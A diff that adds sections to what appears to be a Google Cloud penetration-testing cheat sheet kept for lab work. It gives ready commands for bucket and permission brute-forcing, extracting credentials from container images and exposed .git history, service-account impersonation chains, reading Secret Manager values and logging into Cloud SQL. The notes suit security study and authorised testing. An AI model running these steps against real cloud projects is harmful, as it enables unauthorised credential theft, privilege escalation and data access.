+When you have an active `gcloud` session (SA keyfile or user login) — faster than hand-building REST calls.
+```bash
+gsutil ls gs://<bucket>/                  # list — same storage.objects.list requirement as REST, will fail identically if denied
+gsutil ls gs://<bucket>/<prefix>          # list a specific "directory" inside the bucket
+gsutil stat gs://<bucket>/<object>        # metadata for one object without downloading — confirms existence + size/type cheaply
+gsutil cp gs://<bucket>/<object> .        # download to local file
+gsutil cp gs://<bucket>/<object> -        # stream straight to stdout — useful for quick grep/less without leaving a file on disk
+# gcloud storage is the newer equivalent, same permission model, interchangeable syntax:
+gcloud storage ls gs://<bucket>/
+```
+
+## GCS — Bucket/Object Name Bruteforce (no listing permission)
+Same split as S3: public/authenticated read on objects (`storage.objects.get`) does NOT imply listing (`storage.objects.list` / `storage.buckets.list`). If listing is denied, infer object/bucket existence from HTTP status codes.
+
+```bash
+# Unauthenticated object-name fuzzing inside a KNOWN bucket (look for backup/config files)
+ffuf -w backup_files_only.txt -u https://storage.googleapis.com/<bucket>/FUZZ -mc 200 -c
+
+# Authenticated bucket-NAME fuzzing across a project (bucket namespace is globally unique, like S3)
+git clone https://github.com/RhinoSecurityLabs/GCPBucketBrute && cd GCPBucketBrute
+gcpbucketbrute -k <company-keyword> -f <service-account-key.json>
+# -k generates permutations (web-<kw>, tmp-<kw>, <kw>001...) · -f auths the check so you learn get vs list vs none per hit
+# _pickle.PicklingError → dockerize it (see write-up), run with -v /tmp:/tmp -f /tmp/key.json
+```
+
+```bash
+# Custom wordlist from target's own content — often beats generic lists for weak human-chosen passwords
+cewl https://<target-page> -w wordlist.txt -m 5 --with-numbers
+```
+
+## IAM Permission Fuzzing (`testIamPermissions`)
+No `simulate-principal-policy` equivalent, and `getIamPolicy` itself is a privileged permission most compromised principals lack — so permissions are discovered by guessing, not read.
+
+```bash
+# Manual check — POST a list of permission guesses, API returns the subset you actually hold
+curl -X POST "https://cloudresourcemanager.googleapis.com/v1/projects/<project-id>:testIamPermissions" \
+  -H "Authorization: Bearer $(gcloud auth print-access-token)" \
+  -H "Content-Type: application/json" \
+  --data '{"permissions": ["resourcemanager.projects.get", "artifactregistry.repositories.get", "storage.buckets.get"]}'
+
+# Full exhaustive permission list for a resource TYPE — straight from GCP itself, best fuzzing wordlist source
+gcloud iam list-testable-permissions //cloudresourcemanager.googleapis.com/projects/<project-id>
+
+# Automated brute across known roles/permissions — clone once, reuse every lab
+git clone https://github.com/hac01/gcp-iam-brute.git && cd gcp-iam-brute && pip3 install -r requirements.txt
+iam_brute_gcp --access-token $(gcloud auth print-access-token) --project-id <project-id> --service-account-email $(gcloud auth list --filter=status:ACTIVE --format="value(account)")
+```
+> Both `gcpbucketbrute.py` and `gcp-iam-brute/main.py` hardcode relative paths (`./permutations.txt`, `roles`) resolved from CWD, not script location — breaks the moment you symlink them for global use. Patched both to resolve relative to `os.path.dirname(os.path.realpath(__file__))` — must be `realpath`, not `abspath`: `abspath` does NOT follow symlinks, so `__file__` still resolves to the symlink's own location (e.g. `~/.local/bin/`) instead of the real script dir, and the data file lookup fails right where the symlink lives. Then symlinked into `~/.local/bin`:
+```bash
+ln -sf <path>/GCPBucketBrute/gcpbucketbrute.py ~/.local/bin/gcpbucketbrute
+ln -sf <path>/gcp-iam-brute/main.py ~/.local/bin/iam_brute_gcp
+```
+
+## Artifact Registry (GCP's ECR equivalent)
+```bash
+# repo → package → version(sha256 digest) hierarchy — check OLDER versions, secrets get removed between them
+gcloud artifacts repositories list --project=<project-id> --format="table[box](name, format, mode, LOCATION)"
+gcloud artifacts packages list --repository <repo> --location <region> --project=<project-id>
+gcloud artifacts versions list --repository <repo> --location <region> --package <package> --project=<project-id>
+# Also check auto-generated repos (e.g. "gcf-artifacts" for Cloud Functions Gen2 deploys) — not just the obvious one
+
+gcloud auth configure-docker <region>-docker.pkg.dev
+docker pull <region>-docker.pkg.dev/<project>/<repo>/<package>@sha256:<digest>
+```
+
+### TruffleHog on Docker images
+```bash
+# MUST pin the exact digest you pulled — omitting it defaults to :latest and 404s (MANIFEST_UNKNOWN)
+trufflehog docker --image <region>-docker.pkg.dev/<project>/<repo>/<package>@sha256:<digest>
+```
+> TruffleHog only prints WHERE a secret is (file path + layer) via regex/entropy detectors — not always the full raw value, and it can miss creds entirely (wrong format/location). Always also manually walk the container:
+```bash
+docker run -d <image>
+docker ps
+docker exec -it <container-id> /bin/sh      # look around by hand — configs, app dirs, anything named *key*/*cred*
+docker cp <container-id>:/path/to/keyfile.json ./keyfile.json   # pull the actual file out, don't just eyeball it in the shell
+```
+
+### Credential chaining
+Each leaked SA key can have a completely different permission set. Every time you find a new key: activate it, re-run `testIamPermissions`/`gcp-iam-brute` fresh — don't assume it inherits anything from the previous one.
+```bash
+gcloud auth activate-service-account --key-file=<new-key>.json
+gcloud config set project <project-id>
+```
+
+## Exposed .git → credential mining
+Deploying by `git clone`-ing straight into the web root leaves `.git/` reachable over HTTP (`nmap -sC` flags it). `git rm`/deleting a file in a new commit does NOT remove it from history — it's still a blob in the object store.
+```bash
+git-dumper http://<target>/ <output-dir>   # cleaner than wget -r — reconstructs a usable working tree, not just raw .git objects
+cd <target>/ && git log --all          # look across every branch, not just current
+git branch -a
+git log --all --diff-filter=D --summary   # find deleted files across all branches — "Delete token.json" is a huge signal
+git show <commit>^:path/to/token.json > token.json   # ^ = parent commit, i.e. state BEFORE the delete
+gcloud auth activate-service-account --key-file=token.json
+```
+
+## Service Account Impersonation (`serviceAccountTokenCreator`) — GCP's `sts:AssumeRole`
+Critical model difference from AWS: in AWS, "who can assume role X" lives in role X's OWN trust policy. In GCP, "who can impersonate SA Y" lives in an IAM binding **on SA Y itself** (`roles/iam.serviceAccountTokenCreator`, member = your current principal) — not on your principal's policy. So recon means checking every OTHER SA's own policy for a binding that mentions you, not reading your own permissions.
+
+```bash
+# Full project IAM policy in one shot — needs resourcemanager.projects.getIamPolicy (often missing, see IAM Permission Fuzzing above)
+gcloud projects get-iam-policy <project-id> --format=json > project.json
+
+# Visualize instead of reading raw JSON bindings by hand
+git clone https://github.com/hac01/iam-policy-visualize && cd iam-policy-visualize
+python3 main.py project.json
+
+# What does a custom role actually grant?
+gcloud iam roles describe <CustomRoleName> --project=<project-id>
+
+# THE key recon step: check EVERY other SA's own policy for a serviceAccountTokenCreator/serviceAccountUser
+# binding naming your current principal — CustomAppDevRole-style roles often grant iam.serviceAccounts.getIamPolicy + .list for exactly this
+gcloud iam service-accounts list --project=<project-id>
+gcloud iam service-accounts get-iam-policy <candidate-sa-email>
+
+# Impersonate — all subsequent gcloud commands run AS the target SA (token exchange happens transparently per-call)
+gcloud config set auth/impersonate_service_account <target-sa-email>
+gcloud config list
+# ... do stuff ...
+gcloud config unset auth/impersonate_service_account   # ALWAYS unset when done — leaks into later sessions/labs otherwise
+
+# For curl/non-gcloud tools that need an explicit token instead of the transparent per-call exchange:
+gcloud auth print-access-token --impersonate-service-account=<target-sa-email>
+
+# What does the impersonated identity actually have?
+gcloud projects get-iam-policy <project-id> --flatten="bindings[].members" \
+  --format='table(bindings.role, bindings.members)' \
+  --filter="bindings.members:<target-sa-email>"
+```
+
+### Implicit Delegation — multi-hop chains (`iam.serviceAccounts.implicitDelegation`)
+Different right from `serviceAccountTokenCreator`: implicitDelegation on SA B lets you use B as a DELEGATE when generating a token for SA C — even without a direct tokenCreator binding on B or C. Chain: `you --(implicitDelegation)--> B --(serviceAccountTokenCreator)--> C`. `gcloud config set auth/impersonate_service_account` only handles a single hop — multi-hop needs the REST API directly:
+```bash
+# Recon: check EVERY SA's own get-iam-policy for implicitDelegation and tokenCreator bindings separately — the two roles can sit on different SAs in the same chain
+gcloud iam service-accounts get-iam-policy <candidate-sa>
+
+ACCESS_TOKEN=$(gcloud auth print-access-token)
+curl -X POST \
+  "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/<target-sa-C>:generateAccessToken?access_token=${ACCESS_TOKEN}" \
+  -H "Content-Type: application/json" \
+  --data '{"delegates": ["projects/-/serviceAccounts/<intermediate-sa-B>"], "scope": ["https://www.googleapis.com/auth/cloud-platform"]}'
+
+# Validate the resulting token
+curl "https://www.googleapis.com/oauth2/v3/tokeninfo?access_token=<token>"
+```
+> The resulting token is a bare bearer token, not a keyfile — `iam_brute_gcp`/`gcp-iam-brute` accepts `--access-token` directly for exactly this case (no `gcloud auth activate-service-account` possible without a keyfile).
+
+## Cloud Functions — source code retrieval
+```bash
+curl -H "Authorization: Bearer <token>" \
+  "https://cloudfunctions.googleapis.com/v1/projects/<project-id>/locations/-/functions"
+```
+> The `sourceUploadUrl` field in the response is a write-only upload target used during deployment — curling it does NOT return the source. Get the actual code via the auto-created, predictably-named source bucket instead: `gcf-sources-<project-build-number>-<region>` (build number comes from `buildName` in the same response). List/download it exactly like any other GCS bucket (see Cloud Storage REST enumeration above) — check every version, older ones may differ from current.
+> Gotcha: quote the whole download URL as ONE string in curl — manually backslash-escaping `?`/`&` outside quotes breaks the query string and GCS returns `"Only media downloads requests can be sent to /download/*"` instead of the file.
+
+## Cloud Source Repositories (GCP's CodeCommit equivalent)
+```bash
+gcloud source repos list --project=<project-id>
+gcloud source repos clone <repo-name> --project=<project-id>
+```
+> Same lesson as SharePoint/Wiki hunting in AWS engagements — internal docs/guides repos are a prime source of hardcoded DB connection strings and credentials.
+
+## Secret Manager (GCP's Secrets Manager equivalent)
+```bash
+gcloud secrets list --project=<project-id>                                    # needs secretmanager.secrets.list
+gcloud secrets versions access latest --secret=<secret-name> --project=<id>    # needs secretmanager.versions.get/access
+```
+> Secret NAMES alone are a recon signal — `retail-db-backup-clone`/`customer-app-backend` style naming tells you which SQL instance each credential pairs with before you even read the value. Multiple secrets often map 1:1 to multiple SQL instances in the same project — read `gcloud sql instances list` alongside this to match cred → correct instance (don't assume, cross-check DATABASE_VERSION: MySQL vs PostgreSQL dictates `mysql` vs `psql` client too).
+
+## Cloud SQL
+```bash
+gcloud sql instances list --project=<project-id>   # needs roles/cloudsql.viewer — metadata only (IP, name), not data access
+PGPASSWORD='<password>' psql -h <instance-ip> -U <user> -p 5432 -d postgres -w
+mysql -h <instance-ip> -P 3306 -u <user> -p'<password>'   # MYSQL_* in DATABASE_VERSION → mysql client, not psql
+```
+> Public IP reachable directly from the internet only if the instance's authorized networks allow it — worth checking regardless, cheap to try.
+> Connection snippets found in internal docs/wikis sometimes show `-h $instance-name` (looks like a shell var, isn't one) instead of a real IP — cross-check the actual instance name/IP against `gcloud sql instances list` output rather than trusting the doc literally.
 
 ---
 
